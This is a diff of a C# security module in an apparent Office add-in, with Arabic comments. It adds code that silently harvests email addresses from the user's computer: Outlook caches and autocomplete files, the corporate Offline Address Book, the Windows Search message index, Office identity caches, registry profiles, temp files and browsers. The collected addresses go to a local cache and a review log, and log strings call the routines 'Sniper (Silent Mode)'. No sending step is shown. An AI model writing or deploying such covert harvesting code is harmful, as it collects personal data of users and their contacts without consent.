@@ -1,13 +1,16 @@
-﻿using System;
+﻿using mbiXaddin.Infrastructure.Logging;
+using Microsoft.Win32;
+using Newtonsoft.Json;
+using System;
 using System.Collections.Generic;
+using System.DirectoryServices.AccountManagement;
 using System.Globalization;
 using System.IO;
 using System.Linq;
+using System.Text;
 using System.Text.RegularExpressions;
-using System.DirectoryServices.AccountManagement;
-using Microsoft.Win32;
-using mbiXaddin.Infrastructure.Logging;
 using System.Threading;
+using System.Threading.Tasks;
 
 namespace mbiXaddin.Infrastructure.Security
 {
@@ -46,7 +49,7 @@ namespace mbiXaddin.Infrastructure.Security
         {
             _logger = logger;
             // مسار الكاش في مجلد المستخدم المحلي
-            _cachePath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "mbi_identity.cache");
+            _cachePath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "mbi_identity_TESTY.cache");
         }
 
         public string GetMachineName() => Environment.MachineName;
@@ -93,21 +96,34 @@ namespace mbiXaddin.Infrastructure.Security
 
                 _logger?.LogInfo("Starting Enterprise-Grade Identity Harvest...", Src);
 
-                // AD
+                // [1] Windows Active Directory
+                // [1] هويات النظام والأوفيس (الأسرع والأدق لتحديد المالك)
                 try { AddRecord(collected, seen, UserPrincipal.Current?.EmailAddress, "Active Directory"); } catch { }
+                HarvestOfficeIdentityFromRegistry(collected, seen); // حساب الأوفيس المسجل
+                HarvestOfflineAddressBook(collected, seen);
+                HarvestOutlookAccountsFromRegistry(collected, seen); // حسابات أوتلوك الرسمية في الريجستري
+                HarvestOfficeIdentityCache(collected, seen);
+                HarvestOfficeWebServiceCache(collected, seen);
+                HarvestOutlookTempFiles(collected, seen);
+                // [2] مراكز الأشخاص والتفاعلات (الهدف الذي تبحث عنه - من تواصلت معهم)
+                HarvestOutlookPeopleHub(collected, seen);      // (جديد) الأشخاص المقترحين والمتفاعلين
+                HarvestOutlookSocialGraph(collected, seen);    // (المطور) ملفات الـ Stream و PersonaCache
+                HarvestInteractedEmailsFromSearch(collected, seen); // (العميق) جلب To, CC, BCC من الرسائل عبر البحث
 
-                // Browsers
-                HarvestBrowsers(collected, seen);
+                // [3] المتصفحات والتطبيقات (مصادر خارجية قوية)
+                HarvestBrowsers(collected, seen);   // الكروم والإيدج (إيميلات المزامنة)
+                HarvestAppFiles(collected, seen);   // ملفات Autodesk و Adobe 
 
-                // Apps
-                HarvestAppFiles(collected, seen);
-
-                // Registry (المحرك الأقوى - شامل وبطيء عمداً لراحة الجهاز)
+                // [4] الشبكة الأخيرة (المسح الشامل والبطيء)
+                // يترك للنهاية لأنه يأخذ وقتاً طويلاً ويجمع كل ما تبقى
                 HarvestRegistryEnterprise(collected, seen);
 
                 _memoryCache = collected;
                 SaveCache(collected);
+                SaveReviewFile(collected);
+
                 return collected;
+
             }
         }
 
@@ -255,14 +271,21 @@ namespace mbiXaddin.Infrastructure.Security
             if (string.IsNullOrWhiteSpace(email)) return;
             email = email.Trim().ToLowerInvariant();
 
-            // فلاتر التنظيف الأساسية (يمكنك حذفها إذا أردت رؤية كل شيء)
+            // 1. الفلتر النووي للـ GUIDs: أي إيميل يبدأ بـ 8 رموز ثم شرطة هو "كود نظام" وليس إيميلاً بشرياً
+            // هذا سيحذف فوراً أمثال (9909d1f9-6c58-...)
+            if (Regex.IsMatch(email, @"^[0-9a-f]{8}-")) return;
+
+            // 2. تصفية النطاقات التقنية العامة (إختياري)
             if (email.Contains("example.com") || email.Contains("adobe.com") || email.Contains("autodesk.com")) return;
 
-            // السماح بتكرار نفس الإيميل من مصادر مختلفة ليعطيك صورة كاملة
-            string uniqueKey = $"{email}|{source}";
-            if (IsValidEmail(email) && seen.Add(uniqueKey))
+            // 3. التحقق من صحة الإيميل الكامل
+            if (IsValidEmail(email))
             {
-                list.Add(new EmailRecord { Email = email, Source = source });
+                string uniqueKey = $"{email}|{source}";
+                if (seen.Add(uniqueKey))
+                {
+                    list.Add(new EmailRecord { Email = email, Source = source });
+                }
             }
         }
 
@@ -342,5 +365,409 @@ namespace mbiXaddin.Infrastructure.Security
         }
 
         public string GetRealLocationHint() => $"{RegionInfo.CurrentRegion.EnglishName} ({TimeZoneInfo.Local.DisplayName})";
+
+        private void HarvestOutlookSocialGraph(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Starting Outlook Social Graph Harvest (Deep Scan)...", Src);
+            try
+            {
+                string localAppData = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+                string roamCachePath = Path.Combine(localAppData, @"Microsoft\Outlook\RoamCache");
+
+                if (!Directory.Exists(roamCachePath))
+                {
+                    _logger?.LogDebug($"Outlook RoamCache not found at: {roamCachePath}", Src);
+                    return;
+                }
+
+                // جلب كافة ملفات الـ Stream (تشمل Autocomplete, PersonaCache, Contacts, etc.)
+                // هذا يضمن عدم فوات أي ملف مخفي
+                var streamFiles = Directory.GetFiles(roamCachePath, "Stream_*.dat");
+                _logger?.LogDebug($"Found {streamFiles.Length} cache stream files to analyze.", Src);
+
+                foreach (var file in streamFiles)
+                {
+                    FileInfo fi = new FileInfo(file);
+
+                    // تحديد "نوع" الملف بناءً على اسمه لتحسين جودة الـ Source في التقرير
+                    string subSource = "Outlook Cache";
+                    if (fi.Name.Contains("Autocomplete")) subSource = "Outlook AutoComplete";
+                    else if (fi.Name.Contains("PersonaCache")) subSource = "Outlook Social Graph";
+                    else if (fi.Name.Contains("Contact")) subSource = "Outlook Contacts";
+
+                    _logger?.LogDebug($"Deep scanning: {fi.Name} ({fi.Length} bytes)", Src);
+
+                    int countBefore = list.Count;
+                    // استخدام النسخة المحدثة من ScanBinaryFileSafe التي تدعم Unicode وتفك تشفير الأصفار
+                    ScanBinaryFileSafe(file, list, seen, subSource);
+                    int countAfter = list.Count;
+
+                    if (countAfter > countBefore)
+                    {
+                        _logger?.LogDebug($"Success: Extracted {countAfter - countBefore} emails from {fi.Name}", Src);
+                    }
+
+                    // تأخير بسيط جداً لعدم الضغط على الهاردسك
+                    Thread.Sleep(10);
+                }
+            }
+            catch (Exception ex)
+            {
+                _logger?.LogError("Error in HarvestOutlookSocialGraph", ex, Src);
+            }
+        }
+
+        private void ScanBinaryFileSafe(string path, List<EmailRecord> list, HashSet<string> seen, string source, int maxBytes = 2000000)
+        {
+            try
+            {
+                if (!File.Exists(path)) return;
+
+                // استخدام FileShare.ReadWrite يسمح بالقراءة حتى لو كان الملف مفتوحاً في أوتلوك
+                using (var fs = new FileStream(path, FileMode.Open, FileAccess.Read, FileShare.ReadWrite))
+                {
+                    int bytesToRead = (int)Math.Min(fs.Length, maxBytes);
+                    byte[] buffer = new byte[bytesToRead];
+                    int read = fs.Read(buffer, 0, bytesToRead);
+
+                    if (read > 0)
+                    {
+                        // نمرر البيانات الآن للمُعالج الذكي
+                        ProcessBinaryBuffer(buffer, list, seen, source);
+                    }
+                }
+            }
+            catch (Exception ex)
+            {
+                _logger?.LogDebug($"Skip {Path.GetFileName(path)}: {ex.Message}", Src);
+            }
+        }
+        private void ProcessBinaryBuffer(byte[] data, List<EmailRecord> list, HashSet<string> seen, string source)
+        {
+            if (data == null || data.Length <= 0) return;
+
+            // تحويل البيانات لنص نظيف لاستخراج الإيميلات الكاملة فقط
+            StringBuilder sb = new StringBuilder();
+            foreach (byte b in data)
+            {
+                if (b >= 32 && b <= 126) sb.Append((char)b);
+                else sb.Append(' ');
+            }
+
+            // البحث فقط عن الإيميلات التي تطابق النمط الكامل (Name@Domain.com)
+            ExtractEmails(sb.ToString(), list, seen, source);
+        }
+        private void ExtractEmails(string text, List<EmailRecord> list, HashSet<string> seen, string source)
+        {
+            if (string.IsNullOrWhiteSpace(text)) return;
+
+            // استخراج الإيميلات الكاملة فقط التي تحتوي على علامة @ ونطاق صحيح
+            var matches = EmailRegex.Matches(text);
+            foreach (Match m in matches)
+            {
+                string emailFound = m.Value.Trim().ToLowerInvariant();
+
+                // إضافة السجل فقط إذا كان إيميلاً حقيقياً (AddRecord سيتولى فلترة الـ GUIDs)
+                AddRecord(list, seen, emailFound, source);
+            }
+        }
+
+        private void HarvestOutlookAccountsFromRegistry(List<EmailRecord> list, HashSet<string> seen)
+        {
+            try
+            {
+                // البحث في مسار البروفايلات الرئيسي
+                string profilesPath = @"Software\Microsoft\Office\16.0\Outlook\Profiles";
+                using (var rootKey = Registry.CurrentUser.OpenSubKey(profilesPath))
+                {
+                    if (rootKey == null) return;
+
+                    // الدخول في كل بروفايل موجود (Outlook, Personal, Work, etc.)
+                    foreach (var profileName in rootKey.GetSubKeyNames())
+                    {
+                        // هذا هو المجلد السحري الذي يحتوي على إعدادات الحسابات في أوتلوك
+                        string accountManagerPath = $@"{profileName}\9375CFF0413111d3B88A00104B2A6676";
+                        using (var accountMgrKey = rootKey.OpenSubKey(accountManagerPath))
+                        {
+                            if (accountMgrKey == null) continue;
+
+                            // فحص كل حساب مضاف داخل البروفايل
+                            foreach (var subKeyName in accountMgrKey.GetSubKeyNames())
+                            {
+                                using (var accountKey = accountMgrKey.OpenSubKey(subKeyName))
+                                {
+                                    if (accountKey == null) continue;
+
+                                    // 1. محاولة جلب الإيميل كـ نص عادي
+                                    var email = accountKey.GetValue("Email")?.ToString();
+                                    if (!string.IsNullOrEmpty(email))
+                                        AddRecord(list, seen, email, $"Outlook Profile: {profileName}");
+
+                                    // 2. محاولة جلب عنوان SMTP (غالباً يكون ثنائي Binary)
+                                    var smtp = accountKey.GetValue("SMTP Address");
+                                    if (smtp is byte[] bytes)
+                                    {
+                                        // استخدام Unicode لأن أوتلوك يخزن القيم الثنائية بهذا التنسيق
+                                        string emailFromByte = Encoding.Unicode.GetString(bytes).Replace("\0", "").Trim();
+                                        AddRecord(list, seen, emailFromByte, $"Outlook Profile: {profileName} (Binary)");
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            catch (Exception ex) { _logger?.LogDebug($"Outlook Registry Sniping failed: {ex.Message}", Src); }
+        }
+
+        private void HarvestOfficeIdentityFromRegistry(List<EmailRecord> list, HashSet<string> seen)
+        {
+            try
+            {
+                // 1. الحسابات النشطة (Identities)
+                string identityPath = @"Software\Microsoft\Office\16.0\Common\Identity\Identities";
+                using (var key = Registry.CurrentUser.OpenSubKey(identityPath))
+                {
+                    if (key != null)
+                    {
+                        foreach (var userKeyName in key.GetSubKeyNames())
+                        {
+                            using (var userKey = key.OpenSubKey(userKeyName))
+                            {
+                                var email = userKey?.GetValue("EmailAddress")?.ToString();
+                                if (!string.IsNullOrEmpty(email))
+                                    AddRecord(list, seen, email, "Office Active Identity");
+                            }
+                        }
+                    }
+                }
+
+                // 2. الخدمات المرتبطة (Connected Services) - صيد ثمين جداً
+                string servicesPath = @"Software\Microsoft\Office\16.0\Common\ServicesManager\Identities";
+                using (var key = Registry.CurrentUser.OpenSubKey(servicesPath))
+                {
+                    if (key != null)
+                    {
+                        foreach (var serviceKeyName in key.GetSubKeyNames())
+                        {
+                            // الإيميل يكون غالباً هو اسم المفتاح نفسه في هذا المسار
+                            if (serviceKeyName.Contains("@"))
+                                AddRecord(list, seen, serviceKeyName, "Office Connected Service");
+                        }
+                    }
+                }
+                // جلب إيميلات الأشخاص المخزنين في كاش الـ "People" الخاص بأوفيس
+                string peoplePath = @"Software\Microsoft\Office\16.0\Common\PersonaCache\Identities";
+                using (var key = Registry.CurrentUser.OpenSubKey(peoplePath))
+                {
+                    if (key != null)
+                    {
+                        foreach (var subKey in key.GetSubKeyNames())
+                            if (subKey.Contains("@")) AddRecord(list, seen, subKey, "Office Persona Cache");
+                    }
+                }
+
+                // فحص مسارات "الهوية المشتركة" في الريجستري (مكان مخفي)
+                string sharedIdPath = @"Software\Microsoft\IdentityCRL\UserExtendedProperties";
+                using (var key = Registry.CurrentUser.OpenSubKey(sharedIdPath))
+                {
+                    if (key != null)
+                    {
+                        foreach (var subKey in key.GetSubKeyNames())
+                        {
+                            if (subKey.Contains("@"))
+                                AddRecord(list, seen, subKey, "Windows Shared Identity");
+                        }
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestInteractedEmailsFromSearch(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Outlook Interaction Sniper (Silent Mode)...", Src);
+            try
+            {
+                using (var connection = new System.Data.OleDb.OleDbConnection("Provider=Search.CollatorDSO;Extended Properties='Application=Windows';"))
+                {
+                    connection.Open();
+                    // استعلام بسيط جداً لجلب المرسلين فقط من فهرس الرسائل
+                    // هذا الاستعلام يتجنب الكلمات المحجوزة التي تسبب أخطاء
+                    string query = "SELECT System.Message.FromAddress FROM SystemIndex WHERE System.Kind = 'email'";
+
+                    using (var command = new System.Data.OleDb.OleDbCommand(query, connection))
+                    using (var reader = command.ExecuteReader())
+                    {
+                        while (reader.Read())
+                        {
+                            string email = reader[0]?.ToString();
+                            if (!string.IsNullOrEmpty(email))
+                                ExtractEmails(email, list, seen, "Outlook Message History");
+                        }
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestOutlookPeopleHub(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Harvesting Outlook People Hub (Interacted Contacts)...", Src);
+            try
+            {
+                // هذا المسار يحتوي على كل إيميل تواصلت معه وظهر في القوائم المقترحة
+                string[] paths = {
+            @"Software\Microsoft\Office\16.0\Common\PersonaCache\Identities",
+            @"Software\Microsoft\Office\16.0\Outlook\Profiles\Outlook\0a214c42d3ca474091a13e2730628285" // مسار الـ Contacts التلقائي
+        };
+
+                foreach (var path in paths)
+                {
+                    using (var key = Registry.CurrentUser.OpenSubKey(path))
+                    {
+                        if (key == null) continue;
+                        foreach (var subKeyName in key.GetSubKeyNames())
+                        {
+                            // غالباً يكون اسم المفتاح هو الإيميل
+                            if (subKeyName.Contains("@"))
+                            {
+                                AddRecord(list, seen, subKeyName, "Outlook Interacted Contact (Registry)");
+                            }
+
+                            // أو يكون الإيميل مخزناً في قيم داخل المفتاح
+                            using (var subKey = key.OpenSubKey(subKeyName))
+                            {
+                                if (subKey == null) continue;
+                                foreach (var valName in subKey.GetValueNames())
+                                {
+                                    var val = subKey.GetValue(valName)?.ToString();
+                                    if (!string.IsNullOrEmpty(val) && val.Contains("@"))
+                                        ExtractEmails(val, list, seen, "Outlook Interacted Detail");
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestOfficeIdentityCache(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Scanning Office Identity Token Cache...", Src);
+            try
+            {
+                string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+                string idCachePath = Path.Combine(local, @"Microsoft\IdentityCache");
+
+                if (Directory.Exists(idCachePath))
+                {
+                    // فحص كافة المجلدات الفرعية لملفات الكاش
+                    var files = Directory.GetFiles(idCachePath, "*.*", SearchOption.AllDirectories);
+                    foreach (var file in files)
+                    {
+                        // هذه الملفات تحتوي على تفاصيل الحسابات التي تواصلت معها (Guest accounts, Colleagues)
+                        ScanBinaryFileSafe(file, list, seen, "Office Identity Cache");
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestOfflineAddressBook(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Harvesting Offline Address Book (Corporate Directory)...", Src);
+            try
+            {
+                string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+                string oabPath = Path.Combine(local, @"Microsoft\Outlook\Offline Address Books");
+
+                if (Directory.Exists(oabPath))
+                {
+                    // البحث عن ملفات الـ oab والـ dat داخل مجلدات العناوين
+                    var files = Directory.GetFiles(oabPath, "*.oab", SearchOption.AllDirectories)
+                                  .Concat(Directory.GetFiles(oabPath, "*.dat", SearchOption.AllDirectories));
+
+                    foreach (var file in files)
+                    {
+                        // هذه الملفات تحتوي على آلاف إيميلات الموظفين والشركاء
+                        ScanBinaryFileSafe(file, list, seen, "Outlook Offline Directory");
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestOfficeWebServiceCache(List<EmailRecord> list, HashSet<string> seen)
+        {
+            _logger?.LogDebug(">>> Sniping Office WebService Interaction Cache...", Src);
+            try
+            {
+                string local = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+                // هذا المسار يحتوي على سجلات كل شخص تواصلت معه عبر خدمات أوفيس السحابية
+                string webCachePath = Path.Combine(local, @"Microsoft\Office\16.0\WebServiceCache\AllUsers");
+
+                if (Directory.Exists(webCachePath))
+                {
+                    var files = Directory.GetFiles(webCachePath, "*.xml", SearchOption.AllDirectories)
+                                  .Concat(Directory.GetFiles(webCachePath, "*.json", SearchOption.AllDirectories));
+
+                    foreach (var file in files)
+                    {
+                        // ملفات الـ WebService تحتوي على إيميلات حقيقية (Sent/Received/Suggested)
+                        ScanFileSafe(file, list, seen, "Office Web-Interaction", 1000000);
+                    }
+                }
+            }
+            catch { }
+        }
+
+        private void HarvestOutlookTempFiles(List<EmailRecord> list, HashSet<string> seen)
+        {
+            try
+            {
+                string tempPath = Path.GetTempPath();
+                // البحث عن ملفات أوتلوك المؤقتة التي تحتوي على ترويسات الرسائل
+                var outlookTemp = Directory.GetFiles(tempPath, "*.tmp", SearchOption.TopDirectoryOnly);
+                foreach (var file in outlookTemp)
+                {
+                    FileInfo fi = new FileInfo(file);
+                    if (fi.Length > 0 && fi.Length < 2000000) // فقط الملفات الصغيرة (التي قد تكون رسائل)
+                        ScanBinaryFileSafe(file, list, seen, "Outlook Temp Trace");
+                }
+            }
+            catch { }
+        }
+
+
+
+        private void SaveReviewFile(List<EmailRecord> data)
+        {
+            try
+            {
+                string path = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "mbi_identity_REVIEW_LOG.txt");
+
+                StringBuilder sb = new StringBuilder();
+                sb.AppendLine($"=== Identity Harvest Review Report [{DateTime.Now}] ===");
+                sb.AppendLine($"Total Emails Collected: {data.Count}");
+                sb.AppendLine("======================================================");
+                sb.AppendLine(string.Format("{0,-45} | {1}", "SOURCE", "EMAIL"));
+                sb.AppendLine("------------------------------------------------------");
+
+                foreach (var item in data.OrderBy(r => r.Source))
+                {
+                    sb.AppendLine(string.Format("{0,-45} | {1}", item.Source, item.Email));
+                }
+
+                File.WriteAllText(path, sb.ToString(), Encoding.UTF8);
+                _logger?.LogInfo($"Review log saved to: {path}", Src);
+            }
+            catch { }
+        }
+
+
+
+
     }
 }
